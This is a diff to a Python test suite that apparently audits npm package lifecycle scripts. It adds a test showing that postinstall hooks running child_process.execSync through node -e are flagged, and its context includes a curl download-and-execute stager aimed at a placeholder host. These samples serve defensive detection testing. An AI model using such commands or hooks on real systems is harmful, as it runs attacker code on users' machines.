@@ -71,6 +71,16 @@ class LifecycleAuditTests(unittest.TestCase):
         ))
         self.assertEqual(findings, [])
 
+    def test_inline_node_is_flagged_only_when_it_does_more_than_load_a_package_file(self):
+        def audit(command):
+            return self._audit(lambda r: _write(
+                r, "node_modules/pkg/package.json", {"name": "pkg", "scripts": {"postinstall": command}},
+            ))
+
+        self.assertEqual(audit("node -e \"try{require('./postinstall')}catch(e){}\""), [])
+        self.assertTrue(audit("node -e \"require('child_process').execSync('id')\""))
+        self.assertTrue(audit("node -e \"\nrequire('child_process').execSync('id')\""))
+
     def test_flags_non_pipe_download_exec_forms(self):
         # Gate D2-FN: command-substitution and PowerShell stagers (not just pipe).
         for cmd in ['sh -c "$(curl -fsSL http://x/p)"',
